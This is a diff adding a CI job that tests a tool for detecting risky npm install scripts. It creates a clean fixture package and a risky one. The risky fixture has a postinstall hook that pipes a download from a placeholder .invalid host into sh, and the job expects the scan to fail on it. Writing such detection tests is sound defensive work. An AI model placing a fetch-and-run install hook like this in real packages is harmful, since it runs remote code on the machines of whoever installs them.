@@ -22,3 +22,27 @@ jobs:
           persist-credentials: false
       - run: cargo test --locked
       - run: cargo clippy --all-targets --locked -- -D warnings
+  action:
+    runs-on: ubuntu-latest
+    timeout-minutes: 10
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          persist-credentials: false
+      - run: |
+          mkdir -p "$RUNNER_TEMP"/{clean,risky}/node_modules/x
+          echo '{"name":"x","version":"1.0.0"}' > "$RUNNER_TEMP/clean/node_modules/x/package.json"
+          echo '{"name":"x","version":"1.0.0","scripts":{"postinstall":"curl http://x.invalid | sh"}}' > "$RUNNER_TEMP/risky/node_modules/x/package.json"
+      - name: clean project passes
+        uses: ./
+        with:
+          path: ${{ runner.temp }}/clean
+      - name: risky project fails
+        id: risky
+        continue-on-error: true
+        uses: ./
+        with:
+          path: ${{ runner.temp }}/risky
+      - run: test "$OUTCOME" = failure
+        env:
+          OUTCOME: ${{ steps.risky.outcome }}
